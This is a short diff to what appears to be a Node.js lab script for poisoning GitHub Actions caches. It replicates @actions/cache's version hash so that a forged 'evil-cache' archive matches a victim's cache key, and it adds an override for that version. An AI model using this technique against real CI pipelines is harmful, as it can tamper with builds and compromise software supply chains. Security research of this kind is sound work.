@@ -16,8 +16,8 @@ async function main() {
   const victimPath = process.env.INPUT_VICTIM_PATH || "/tmp/sec-cache-lab/victim-data";
   const archivePath = process.env.INPUT_ARCHIVE_PATH || "/tmp/evil-cache.tzst";
 
-  // replicate @actions/cache getCacheVersion(paths, 'zstd', false) on Linux
-  const version = crypto.createHash("sha256")
+  // explicit version wins; otherwise replicate @actions/cache getCacheVersion
+  const version = process.env.INPUT_VERSION || crypto.createHash("sha256")
     .update([victimPath, "zstd", "1.0"].join("|")).digest("hex");
   log("key:", key, "version:", version);
 
